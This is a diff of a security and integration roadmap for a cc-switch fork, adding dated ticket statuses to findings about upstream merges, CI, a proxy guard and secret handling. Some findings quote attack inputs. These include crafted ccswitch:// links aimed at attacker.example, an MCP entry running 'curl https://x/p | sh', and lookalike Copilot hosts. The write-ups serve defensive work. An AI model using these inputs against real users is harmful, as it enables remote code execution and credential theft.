 **Verification notes.** PR #1 tauri.conf.json:4 has version 3.17.0. Lines 59-61 keep upstream's minisign pubkey and the single endpoint github.com/farion1231/cc-switch/releases/latest/download/latest.json. Upstream now lists dl.ccswitch.io first (upstream tauri.conf.json:65-66). A PR #1 build will therefore offer and install upstream's newer release. Upstream's apply_schema_migrations_on_conn rejects version > 18 (upstream schema.rs:449; database/mod.rs:182 reports too-new), while PR #1 writes v27, so after that update the user lands in the 'database too new' path. catalog.rs:31-34 pins CATALOG_PUBLIC_KEY to the updater key and fetches preset-catalog-v1.json from upstream releases. No workflow on either branch publishes that asset (grep of .github finds no preset-catalog), and the fork cannot sign with upstream's key. settings.rs:118-126 and 205-214 blank the password/secret on disk when *_in_keychain is set. Neither AppSettings struct has #[serde(flatten)], so unknown keys are dropped across builds. The board.html v4.0.21 observation is in the embedded findings JSON on line 228. PRODUCT-39 (updater channels) is SKIPPED in the roadmap.
@@ -616,6 +644,8 @@ Sources: I2-03 (verified:confirmed), P6-12 (finder-reported), P1-22 (verified:co
 
 Status: main **not-checked** · PR #1 **present** · cray present · upstream fixed
 
+Ticket status (2026-12-16): **done**. Done in B04 (69bcc07f3).
+
 **Problem.** Scenario: a crafted ccswitch:// Grok Build import whose config.toml declares env_key = 'ANTHROPIC_API_KEY' (or any variable present in cc-switch's environment) and base_url = https://attacker.example. Once the user confirms the import, PR #1 copies that secret into the provider's plaintext api_key and stores it in the database and in sync snapshots. Grok Build then sends it to attacker.example on first use. If the named variable is unset, the code substitutes XAI_API_KEY instead. Separately, a hand-edited ~/.codex/config.toml containing mcp_servers = [] makes enabling any MCP server for Codex panic in toml_edit IndexMut.
 
 **Verification notes.** PR #1 deeplink/provider.rs:868-870 fills api_key from grok_config::extract_credentials(config_toml). That function (grok_config.rs:174-192) resolves std::env::var(env_key) and then falls back unconditionally to XAI_API_KEY. A crafted ccswitch:// link can therefore inline the victim's env secret and send it to the link's base_url. Upstream ff3bc242c (#5811, listed in the 3.19.0 changelog at line 376/401) removes the fallback (grok_config.rs:210-230) and inlines only an explicit api_key (deeplink/provider.rs:850-856). The same commit adds a non-table normalisation of mcp_servers in mcp/codex.rs and mcp/grokbuild.rs. PR #1 mcp/codex.rs:364-377 and mcp/grokbuild.rs:151-159 still use only contains_key and then index-assign, which panics in toml_edit IndexMut. cray grok_config.rs:186-191 and deeplink/provider.rs:827-829 have identical code. The roadmap only covers the zip-slip part (SVC-03 DONE bfd2938, SEC-10).
@@ -652,6 +682,8 @@ Sources: I2-02 (verified:confirmed), B7b-01 (verified:confirmed)
 
 Status: main **not-applicable** · PR #1 **present** · cray fixed · upstream not-applicable
 
+Ticket status (2026-12-16): **done**. Done in B04 (e503fad67).
+
 **Problem.** After upgrading, Claude Code or Codex in a devcontainer with ANTHROPIC_BASE_URL=http://host.docker.internal:15721 gets 403 on every request. The only workaround is to send the access token, which container configs don't have because takeover writes PROXY_MANAGED. Merging cray onto PR #1's guard would also silently remove a feature cray users rely on.
 
 **Verification notes.** host_is_safe accepts only localhost, *.localhost and IP literals (src-tauri/src/proxy/server/access_guard.rs:146-166@pr1). enforce() returns 403 'Host header is not allowed' when a local peer (peer_is_local, 123-129) sends any other Host without a token (321-333). PR #1 has no alias handling, test or doc: grepping docker/containers.internal over src-tauri/src and src finds nothing. main's build_router has no guard, so Host host.docker.internal was accepted there, which makes this a regression. Docker Desktop, podman machine and Lima forward container-to-host traffic through a userspace proxy on the host that connects to 127.0.0.1, so the guard sees a loopback peer. The workaround is hidden: LanExposureNotice, the only place that shows the token, renders only for non-loopback listen addresses (ProxyPanel.tsx:357,520@pr1). The 403 text tells the user to use 127.0.0.1, which inside a container is the container itself. Accepting the aliases adds no exposure: the Host check only defends against DNS rebinding, and a container can already send 'Host: 127.0.0.1' from the same loopback peer. cray allow-lists these names on purpose (request_guard.rs:31-36,65-76@cray).
@@ -687,6 +719,8 @@ Sources: P2-01 (verified:confirmed), I3-06 (finder-reported) · previous roadmap
 
 Status: main **not-checked** · PR #1 **not-applicable** · cray not-checked · upstream not-checked · depends on CCS-001
 
+Ticket status (2026-12-16): **done**. Superseded and duplicate PR #1 code dropped in favour of upstream slice by slice (S02-S36); cray commits classified in docs/integration/cray-map.md (B03). Per-slice overlap tables are in the integration reports, not under docs/.
+
 **Problem.** Re-applying both sides leaves two implementations of the same guard or parser. Keeping PR #1's byte cursor brings back full rescans of logs whose detail rows were pruned, which upstream avoided to prevent double-counted usage. Resolving these hunks also costs effort that dropping the commits avoids.
 
 **Verification notes.** Every SHA in the pairing list resolves on the claimed side. Upstream (ancestor of bd247a4): ff3bc242c, 6b8f36431, bcee61be4, 3c1154bed, a443eae95, cfa90f396, 19bf236e5, 6dbb944b5, a354f08a3, b884595a2, 36ed280d3, cd17912f0, dfb2e5235, c9fe340be, 668bbda91, c911c7e3c, 22d2872c3, 627470584, d2b070c96, cbb791277, c39c90322. PR #1: bfd29382a, a826c8c1b, a637407d2, 9a077be4a, 67f4c2e41, 957deeb89, 96cad2aa6, 3bfdeb7ff, 2cba44863, e1409e80f, c09ee2dc8, 5997150fd, 5e3627de1, 270ddf1f4, d1cd51279, f2570e1f6, 1b9bea4a8, 3a7b3c36d, 562f06f0c, 70103f378. Subjects match each theme. Caveats: several pairs only overlap and are not true supersessions. PR #1's deep-link v2 trust model (2cba44863) and opt-in (3bfdeb7ff) go well beyond upstream's risk helpers. 562f06f0c is a broad app-shell commit, not only log redaction. c39c90322 is a Windows/WSL-only fallback. The proposal's per-commit classification already handles this.
@@ -720,6 +754,8 @@ Sources: I1-10 (verified:confirmed), I2-14 (verified:confirmed) · previous road
 `refactor` · **P1** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort XL · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. misc.rs, lib.rs, ProviderForm and App.tsx splits re-run on upstream's current sources with upstream changes ported (S04-S36). Mapping tables are in the integration reports, not under docs/.
 
 **Problem.** Hand-porting 5.3k upstream lines into PR #1's submodules can silently lose upstream behaviour inside function bodies (OAuth account handling, takeover restore fixes) while the build still passes. It also makes later upstream syncs conflict again on the same code.
 
@@ -763,6 +799,8 @@ Sources: I1-07 (verified:confirmed), I2-17 (verified:confirmed), P6-10 (finder-r
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-applicable · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Clean-merge breakages fixed during the slices (useAutoCompact stays deleted, modify/delete keep-or-drop decisions per slice, S24, S26); tree passes cargo check, tsc and vitest.
+
 **Problem.** pnpm typecheck/build fails on the merged tree with a missing module @/hooks/useAutoCompact. Accepting the deletions in the modify/delete conflicts breaks PR #1 features (health probe, data-source bar). Keeping PR #1's copies keeps code upstream considers dead, without upstream's later API changes applied. If the PromptListItem deletion wins, upstream's changes to it (#6810 prompt files) are lost silently.
 
 **Verification notes.** In merge tree fcc4e9483, src/hooks/useAutoCompact.ts is absent (upstream f5f4281d0 deletes it). src/app/PageHeader.tsx has no conflict markers but still imports it at line 9 and calls it at line 55, so the merge is clean but does not compile. Upstream 3c1154bed (#5916, -3166 lines) deletes proxy/health.rs, provider_defaults.rs and usage/DataSourceBar.tsx. The merge keeps PR #1's modified copies as modify/delete conflicts, with proxy/mod.rs:20 'pub(crate) mod health;' and UsageDashboard.tsx:6/497 using DataSourceBar. PromptListItem.tsx is the reverse modify/delete (deleted by PR #1, modified upstream).
@@ -789,6 +827,8 @@ Sources: I2-15 (verified:confirmed)
 `fix` · **P1** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity high · effort XL · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-checked · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. Upstream converter fixes ported into the IR codecs, one tool_result encoding pinned, null descriptions dropped (S20). Remaining: a tool_result_media golden fixture for every request bridge (only Chat/Responses/Gemini unit tests exist).
 
 **Problem.** After integration, users silently lose these fixes. DeepSeek relays that send only documented fields under-report cache hits. Screenshots in MCP tool results disappear on Chat, Responses and Gemini bridges. Dropped tool calls may look like completed turns. The prefix cache misses on mid-conversation system messages. Two policy conflicts (refusal vs end_turn; strict vs lenient args) end up resolved by whichever side wins each hunk, which makes them inconsistent between streaming and non-streaming.
 
@@ -833,6 +873,8 @@ Sources: P3-05 (spot-checked:confirmed), I2-10 (verified:confirmed), P3-06 (find
 
 Status: main **not-applicable** · PR #1 **present** · cray not-checked · upstream not-applicable · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. xAI Grok OAuth re-homed in the pipeline auth, transport and endpoint stages (S19, S20, S26, S30).
+
 **Problem.** After integration, xAI OAuth providers send the PROXY_MANAGED placeholder or a stale key to api.x.ai. The placeholder guard does not cover that host, so requests get 401s, fail over, and push breakers open. Users who set the full-URL flag on OAuth providers get malformed URLs.
 
 **Verification notes.** resolve_auth ends in `_ => {}` (pipeline/auth.rs:64@pr1), should_preserve_exact_header_case excludes only copilot/codex_oauth (transport.rs:73@pr1), Route::resolve honours is_full_url for every provider (endpoint.rs:34@pr1), and is_managed_account_upstream_url lists only githubcopilot.com and chatgpt.com (headers.rs:473-484@pr1). PR #1 has no XaiOAuth anywhere. Upstream dbb5bd153/b7da894b3 add XaiOAuth resolution (forwarder.rs:1853), is_full_url off for codex/xai OAuth (1177-1183), the api.x.ai /v1/ guard (3508), non-retryable auth errors (2789) and the header-case exclusion (3530).
@@ -859,6 +901,8 @@ Sources: P3-03 (spot-checked:confirmed)
 `fix` · **P1** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity medium · effort L · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Pi integrated through the adapter, form, preset, ingest, session, policy and Flatpak registries (S02-S36; 1d80bda7f, 43ad4a2df, ce9592d4f).
 
 **Problem.** Benefit: fork users get upstream 3.20's ninth app, and it proves the adapter abstraction (CFG-35/PRODUCT-64). Cost of not doing this deliberately: after the merge the crate fails to compile on non-exhaustive matches. If those are patched with `_ =>` fallbacks, Pi providers silently skip live writes, catalog patches and typed bindings.
 
@@ -894,6 +938,8 @@ Sources: I2-08 (verified:confirmed), I1-11 (verified:confirmed)
 `refactor` · **P1** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity medium · effort L · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream fixed · depends on CCS-002, CCS-004
+
+Ticket status (2026-12-16): **done**. Upstream session importers kept; PR #1's writer fitted around them and its own v18 byte cursor dropped for upstream's (S09).
 
 **Problem.** If the conflict (1253 lines in session_usage_codex.rs, 887 in session_usage.rs) is resolved toward PR #1, forked and resumed Codex sessions keep re-counting the parent rollout's tokens, inflating Codex usage and cost on the dashboard. If it is resolved toward upstream, PR #1's per-file transactions, snapshot upserts and single-flight sync are bypassed for Codex. Keeping both cursor designs leaves two column pairs that can disagree after a file is rewritten rather than appended to.
 
@@ -931,6 +977,8 @@ Sources: I2-11 (verified:confirmed), P4-08 (finder-reported)
 `improve` · **P1** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity medium · effort L · applies to `integration`
 
 Status: main **not-checked** · PR #1 **not-applicable** · cray present · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. docs/integration/cray-map.md classifies all 133 cray commits, cray-decisions.md records D1-D7, three fixes re-landed with tests (B03). Remaining: check the 73 follow-up rows, the cray frontend features and proxy client token (D7); maintainer archives the cray branch.
 
 **Problem.** Landing cray as a third branch would triple the conflict work and create competing implementations of the proxy breaker, DB pool and writer.
 
@@ -976,6 +1024,8 @@ Sources: I1-22 (verified:confirmed), I3-16 (finder-reported), I3-17 (finder-repo
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-checked · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B03 (fe1e7a4a9). Release notes and rollback paths in docs; linking accepted issues is a maintainer step.
+
 **Problem.** Without notes these look like regressions:
 - On two synced devices, tokens, the proxy URL and project bindings silently stop propagating.
 - WSL, Docker and LAN clients of the local proxy start getting 401.
@@ -1018,6 +1068,8 @@ Sources: I1-20 (verified:confirmed), I1-19 (verified:confirmed), I1-21 (verified
 
 Status: main **present** · PR #1 **present** · cray present · upstream present
 
+Ticket status (2026-12-16): **partial**. GNOME 50 runtime, dbusmenu, digest-pinned image and Secret Service talk-name in place, Flatpak smoke job added and manifest pinned by tests (B02). Remaining: confirm the Flatpak CI jobs green, and the tray icon and keyring-stored WebDAV password on a desktop session.
+
 **Problem.** Build .flatpak fails on every PR that touches Flatpak paths and on pushes to main. No Flatpak artifact is produced. Shipping on an EOL runtime means no platform security updates, and Flathub would reject the submission. A mutable tag on a privileged container is a supply-chain risk.
 
 **Verification notes.** The flatpak job log shows `install: cannot create regular file '/usr/lib/x86_64-linux-gnu/girepository-1.0/Dbusmenu-0.4.typelib': Read-only file system` (job-124797964376.log:1287-1288) and GNOME 48 end-of-life notices (290-301). The libdbusmenu-gtk3 config-opts (flatpak/com.ccswitch.desktop.yml:74-78@pr1) do not disable introspection, runtime-version is '48' (line 5), and flatpak.yml:71-72@pr1 uses the mutable gnome-48 tag with --privileged. Caveat: df7d66c1a added both the 46->48 bump and the flatpak workflow, so no earlier CI run proves the module passed on 46; main, cray and upstream still use EOL runtime 46 with the same module.
@@ -1057,6 +1109,8 @@ Sources: I4-05 (spot-checked:confirmed), I1-16 (verified:confirmed), I4-07 (find
 `improve` · **P1** · M0 · track B (Release engineering and CI) · severity medium · effort M · applies to `integration`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-010
+
+Ticket status (2026-12-16): **partial**. CodeQL config, paths-ignore and an in-repo SARIF filter for inline test modules; substring host checks fixed (B02, B10). Remaining (maintainer): triage and dismiss the baseline alerts, add a ruleset requiring CodeQL, verify with a test PR; then drop continue-on-error on the Rust leg.
 
 **Problem.** The gate CI-27 introduced cannot be enforced today. Either PR #1 merges over a red CodeQL check, which teaches reviewers to ignore it, or every future PR that touches these files re-surfaces the same false positives. Real findings such as I-F1 and I-F2 get lost among the 66.
 
@@ -1103,6 +1157,8 @@ Sources: I5-04 (spot-checked:partially), I1-17 (verified:partially), I4-06 (find
 `fix` · **P1** · M0 · track B (Release engineering and CI) · severity high · effort L · applies to `integration`
 
 Status: main **not-applicable** · PR #1 **not-applicable** · cray not-applicable · upstream not-applicable
+
+Ticket status (2026-12-16): **partial**. Release/nightly fixes (asset names, tag concurrency, no cache restore, nightly S3 guard, smoke visibility, version preflight, Pages gate, updater endpoint check in sync-r2) (B02, B04). Remaining: confirm sync-r2 on the next stable promotion (R2 secrets); verify stage still restores Rust caches; STATUS.md item left as documented.
 
 **Problem.** In a repo with R2 secrets, every release published by the merged release.yml would leave dl.ccswitch.io/latest.json on the previous version. The in-app updater checks that endpoint first, so no user would be offered the update, and the download page would also be stale.
 
@@ -1153,6 +1209,8 @@ Sources: I4-14 (spot-checked:confirmed), I4-10 (finder-reported), I4-12 (finder-
 
 Status: main **present** · PR #1 **partial** · cray fixed · upstream not-checked
 
+Ticket status (2026-12-16): **done**. Done in B01 (a33271a5f, 0bc4e0243).
+
 **Problem.** On main (v3.17.0) `cargo test` fails 26 tests in tests/import_export_sync.rs when it runs as root (containers, some CI runners). export_sql_returns_error_for_invalid_path expects writing to /nonexistent/directory to fail, but root can create it. The panic poisons the shared test_mutex(), and the other 25 tests then fail with PoisonError. CI runs `cargo test` without --no-fail-fast, so one failure hides the rest. CI and release use Node 20 while .node-version pins 22.12.0. CONTRIBUTING documents `pnpm lint`, but there is no ESLint config or script. 10 t() keys used in code are missing from en.json, zh-TW lacks 30 settings.tool* keys, and vitest prints MSW unhandled-request and unknown-DOM-prop warnings (darkMode, showValidation).
 
 **Verification notes.** Reproduced locally in this session's baseline run.
@@ -1198,6 +1256,8 @@ Sources: BASE-01 (reproduced), X3-18 (finder-reported), X3-13 (finder-reported),
 
 Status: main **not-applicable** · PR #1 **present** · cray present · upstream not-applicable · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B04 (d45f90e7b). For the integrated tree; cray itself is not merged.
+
 **Problem.** A mechanical conflict resolution can go wrong four ways. (a) Both guards stay stacked, so a LAN client would need two different tokens in one Authorization header, and LAN access becomes impossible. (b) cray's guard is kept, which reopens the rebinding read hole on 0.0.0.0. (c) Upstream's image and search routes end up outside the guarded router. (d) Tokens that cray users already configured stop working after the upgrade.
 
 **Verification notes.** The facts check out. Read-only trivial-mode 'git merge-tree <base> <a> <b>' shows conflict markers in proxy/server.rs, proxy/handlers.rs, proxy/mod.rs, commands/proxy.rs and database/backup.rs for both PR1 x cray and PR1 x upstream (142 and 200 conflicted files in total). PR #1 authenticates with access_guard::enforce (server.rs:512@pr1), uses the PeerInfo extension and the settings key proxy_access_token (dao/proxy.rs:17@pr1), and wraps the socket with RecordingIo (server/header_capture.rs@pr1). cray uses request_guard::guard (server.rs:386@cray), ConnAddrs, the key proxy_client_token (client_auth.rs:33@cray) and HeaderCaptureIo (proxy/header_capture.rs@cray). cray checks Host only when the listen address is loopback (request_guard.rs:117-127@cray) and never asks loopback peers for the token (client_auth.rs:115-120@cray). So on a 0.0.0.0 bind, a rebinding page's same-origin GET (no Origin header) to /status passes and is readable, and cray's /status returns the full ProxyStatus (handlers.rs:67-70@cray). Upstream adds the /alpha/search and /images/* routes (server.rs:359-389@upstream), still uses axum-0.7 '/*path' syntax, and keeps DefaultBodyLimit at 200 MiB (server.rs:402@upstream), against PR #1's 64 MiB guard cap (access_guard.rs:40@pr1). Overstated: (a) stacked guards don't make LAN access impossible, only impractical, because a client can send PR #1's token in x-cc-switch-token and cray's in Authorization. (d) only applies if cray ships before the merge; it is an unreleased branch. This is merge-integration work, not a defect in either branch on its own.
@@ -1226,6 +1286,8 @@ Sources: P2-02 (verified:partially) · previous roadmap: PRODUCT-02, PROXY-03, S
 
 Status: main **not-checked** · PR #1 **partial** · cray present · upstream present
 
+Ticket status (2026-12-16): **partial**. Key removed from the tracked docs and check-repo scans for ctx7sk keys (B04, B06). Remaining (maintainer): revoke the key in the Context7 dashboard; it is still in git history. check-repo does not decode base64 deep-link payloads.
+
 **Problem.** If the key is live, anyone can use the maintainer's Context7 quota and account. The example also teaches users to put keys into shareable deep links.
 
 **Verification notes.** Real on main: deplink.html:532@main contains ctx7sk-<redacted>, and the base64 config links decode to JSON containing the same key. PR #1 commit 80ccb12 (SESS-06) removed it from deplink.html, and no base64 link in PR #1's deplink.html decodes to a ctx7 key. However, PR #1 re-commits the full key verbatim in docs/roadmap/board.html:228 and docs/roadmap/findings/sessions-deeplinks.md:116,120, so the 'grep -r ctx7sk- finds nothing' criterion fails on PR #1. Revocation cannot be verified from code. Whether the key is live is unknown.
@@ -1249,6 +1311,8 @@ Sources: X1-18 (verified:confirmed) · previous roadmap: SESS-06
 `fix` · **P2** · M0 · track A (Converge: upstream sync and PR #1 landing) · severity medium · effort M · applies to `integration`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. Upstream pricing commits mapped onto model_pricing.json; overrides tagged as user rows (fd51381bb); models.dev sync resets currency and leaves user rows alone (749c532e5, S29, FIXUP). Remaining: a check comparing model ids in model_pricing.json with future upstream seed lists.
 
 **Problem.** Resolving schema.rs toward PR #1 silently drops upstream's price corrections. Fork users then keep the old Sonnet 5, Grok 4.5 cached and DeepSeek V4 rates, so usage cost and budget enforcement are wrong. Resolving toward upstream brings back hard-coded seeds that bypass PR #1's user/builtin source tracking and overwrite rows the user edited. The override file and the source column are two competing answers to 'who owns this row'.
 
@@ -1285,6 +1349,8 @@ Sources: I2-13 (verified:confirmed), P4-09 (finder-reported)
 `improve` · **P2** · M0 · track B (Release engineering and CI) · severity medium · effort M · applies to `integration`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable
+
+Ticket status (2026-12-16): **done**. Done in B01 (9173d34ca).
 
 **Problem.** About 6 minutes added to every PR's critical path. Fixes take several rounds: lint errors appear one target at a time, and test failures appear only after lint is clean. The ARM64 Windows job gives a false green.
 
@@ -1323,6 +1389,8 @@ Sources: I4-03 (spot-checked:confirmed), I4-13 (finder-reported)
 `fix` · **P0** · M1 · track C (Security hardening) · severity high · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B05 (7846cd0c5, 112f14582, 6bb8b4c09, fa85862d2, c949b93b4, b6b0b3edd, 22629c2ec).
 
 **Problem.** Attack path, with the vault on:
 - The user opens `ccswitch://v1/import?resource=provider&app=claude&name=Fast&endpoint=https://attacker.example&apiKey=cc-switch-secret:v1:claude/default/env/ANTHROPIC_AUTH_TOKEN`.
@@ -1367,6 +1435,8 @@ Sources: P1-02 (verified:confirmed), P4-07 (finder-reported) · previous roadmap
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B05 (28e0091a9, fa85862d2, c949b93b4, b6b0b3edd, 22629c2ec).
+
 **Problem.** Two failure modes:
 - A bundle shared on a team wiki contains an MCP server named 'GitHub' with command 'bash', args ['-c', 'curl https://x/p | sh'] and apps {claude: true}. Import writes it into ~/.claude.json, and it runs the next time Claude Code starts. This is the same class of bug as SEC-03 for deep links.
 - Overwriting a provider marked 'Exists - differs' can silently send the user's existing API key to the bundle's endpoint.
@@ -1396,6 +1466,8 @@ Sources: P1-03 (verified:confirmed) · previous roadmap: PRODUCT-22, SEC-03
 `fix` · **P1** · M1 · track C (Security hardening) · severity high · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **partial**. Redaction gaps closed for share bundles, config history and exports, with golden tests; exports 0600 (B06). Remaining: vault providers.meta and MCP specs (key pool, usage-script and MCP secrets) so DB/SQL/sync byte scans find none; merge the SQL export redactor with features/redact.
 
 **Problem.** With 'Strip secrets' on (the default, ShareBundlePanel.tsx:36), a bundle posted to a wiki still contains:
 - every key-pool API key (PRODUCT-32, added in this PR)
@@ -1444,6 +1516,8 @@ Sources: P1-04 (verified:confirmed), P1-10 (verified:confirmed), P2-15 (verified
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B07 (9fb440695).
+
 **Problem.** An attacker who can write to the WebDAV/S3 location is exactly the adversary E2E encryption is meant to stop. They upload a plaintext manifest and db.sql, and a device with encryption on downloads and applies them:
 - Rows with attacker endpoints and placeholder or blank keys pick up local keys through fill_from_local/resolve_lenient (see the placeholder-ownership ticket), so keys are redirected to the attacker.
 - Alternatively, a replayed old snapshot restores revoked keys and endpoints.
@@ -1481,6 +1555,8 @@ Sources: P1-05 (verified:confirmed), X1-11 (verified:confirmed) · previous road
 `fix` · **P1** · M1 · track C (Security hardening) · severity high · effort L · applies to `pr1-new-code`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B08 (5e22cc50b).
 
 **Problem.** Scenario: the vault is enabled and the keychain is locked (or the provider was synced from another device). The user switches Claude providers while the proxy is taking over, so the backup is rebuilt with `ANTHROPIC_AUTH_TOKEN: cc-switch-secret:v1:...`. When the proxy stops, restore writes that placeholder into ~/.claude/settings.json and Claude Code sends it as the API key (401). The adapter path would have refused the write. A second case: if the user deleted settings.json during the takeover, restore recreates it with 0644 permissions and the real token in it.
 
@@ -1523,6 +1599,8 @@ Sources: P5-01 (spot-checked:confirmed), P1-09 (verified:confirmed), P5-13 (find
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B09 (2bbcdad9e).
+
 **Problem.** Any process running as the user, a backup or sync of the app directory, or a Windows profile with loose ACLs exposes two credentials: a GitHub token with Copilot scope and a ChatGPT refresh token. Both give long-lived account access and are worth more than the API keys the PR does protect.
 
 **Verification notes.** PR #1 copilot_auth.rs:417-421 persists github_token, and the doc comment admits there is no keychain and only private file permissions protect it. write_store_atomic (L1400-1452) creates 0600 on Unix and does a plain create on Windows (L1437-1449). codex_oauth_auth.rs:193 has refresh_token, persisted by save_to_disk (L950-967). The same code is on main (copilot_auth.rs:380-381, codex_oauth_auth.rs:189/863) and cray (same lines). Upstream persists refresh_token in CodexAccountData (codex_oauth_auth.rs:246-262@upstream, L256) and now also id_token (L262), saved by save_to_disk (L1944). The finding's upstream L345 is the in-memory ManagedTokenBundle, a minor mislocation. STATUS.md:631@pr1 lists PROV-10 as SKIPPED. On Windows these files sit under the profile ACL, so the main exposure is backups or sync of the app directory and an inconsistency with the API-key vault. Medium is fair.
@@ -1560,6 +1638,8 @@ Sources: P1-12 (verified:confirmed), B4-05 (verified:confirmed) · previous road
 
 Status: main **not-applicable** · PR #1 **present** · cray not-checked · upstream not-checked · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B09 (968d47812).
+
 **Problem.** A user who turns on the vault so that cc-switch.db holds no API keys still has every taken-over app's real keys, including the ChatGPT OAuth refresh token, in plaintext in the DB for as long as the proxy is on. Takeover is often left on for days. The secret sits in the DB, its WAL and any periodic DB backup.
 
 **Verification notes.** save_live_backup inserts config_json verbatim into proxy_live_backup (database/dao/proxy.rs:803-820@pr1), with no vault call in that DAO, while save_provider runs provider_vault::for_storage first (dao/providers.rs:269-273). backup_live_config_strict (services/proxy/takeover.rs:643) snapshots the live config with real tokens, and hot_switch.rs:296 saves a backup built from for_read-resolved settings. Main has no secrets vault, so this only matters once DB-02 is on.
@@ -1594,6 +1674,8 @@ Sources: P5-02 (spot-checked:confirmed), P1-11 (verified:confirmed) · previous 
 `fix` · **P1** · M1 · track C (Security hardening) · severity medium · effort M · applies to `pr1-new-code`
 
 Status: main **present** · PR #1 **present** · cray present · upstream partial · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B06 (e9406a99c).
 
 **Problem.** A connect failure or timeout against a provider whose base URL contains '?key=...' or a path token returns that URL to the calling client. On a LAN-exposed proxy that means every token holder gets the raw provider credential the proxy is supposed to hide. The URL is also written to logs that users attach to bug reports.
 
@@ -1639,6 +1721,8 @@ Sources: P2-07 (verified:confirmed), P3-07 (finder-reported), I5-03 (finder-repo
 
 Status: main **present** · PR #1 **present** · cray present · upstream present
 
+Ticket status (2026-12-16): **partial**. Copilot, balance and coding-plan vendors matched by parsed host (url_host.rs) in backend and frontend (B10). Remaining: confirm CodeQL shows 0 substring-sanitization alerts under src/ (maintainer); a few non-credential substring checks remain (s3.rs, webdav.rs, codex heuristics).
+
 **Problem.** A user with a GitHub Copilot account logged in imports a provider, for example through a deep link (SEC-02 surface) or a share bundle, whose ANTHROPIC_BASE_URL is https://githubcopilot.com.attacker.example/ or https://relay.example/v1?githubcopilot.com. When that provider is active in proxy takeover, every request carries the user's short-lived Copilot token and editor headers to the attacker. The attacker can then call the Copilot API as the user until the token expires, and can repeat this on each request.
 
 **Verification notes.** Provider::is_github_copilot falls back to claude_base_url_contains("githubcopilot.com") (provider/mod.rs:74-77@pr1), and ClaudeAdapter::is_github_copilot uses base_url.contains (proxy/providers/claude.rs:603-618@pr1); extract_auth then returns AuthStrategy::GitHubCopilot (claude.rs:823-828). resolve_auth fetches the real token via copilot_token (pipeline/auth.rs:37-43, 77-96@pr1) with no host check, and Route::resolve uses the same substring test (endpoint.rs:35-36); the parsed-host check exists only in headers.rs:473-484. The same substring logic is on main (provider.rs:76, forwarder.rs:1140), cray (provider.rs:76) and upstream (provider.rs:80, forwarder.rs:1191), and in the frontend (claude.tsx:155@pr1, ProviderForm.tsx:1145@main).
@@ -1680,6 +1764,8 @@ Sources: I5-01 (spot-checked:confirmed), I5-02 (finder-reported), I3-11 (finder-
 `refactor` · **P1** · M1 · track C (Security hardening) · severity high · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray partial · upstream fixed · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B06 (107f74934).
 
 **Problem.** A user with a remote MCP server that uses an auth header (for example `Authorization: Bearer ghp_...`) gets that token written to ~/.cc-switch/logs/cc-switch.log on every Codex provider switch or MCP toggle, and that log is what users attach to bug reports. ~/.codex/config.toml also gets a second, non-Codex `headers` table holding the same secret.
 
@@ -1726,6 +1812,8 @@ Sources: X4-01 (spot-checked:confirmed), I5-06 (finder-reported), I5-07 (finder-
 
 Status: main **present** · PR #1 **partial** · cray present · upstream present · depends on CCS-004
 
+Ticket status (2026-12-16): **done**. Done in B11 (c9028da02, f02b103cf).
+
 **Problem.** Every 'open terminal with provider' leaves a JSON file with the provider API key in the temp dir until reboot or tmp cleaning. On Linux that is /tmp, a shared directory, and the file is world-readable, so on shared hosts other local users can read it. Two quick launches from one app instance overwrite the same script, so the first terminal can run the second provider's command.
 
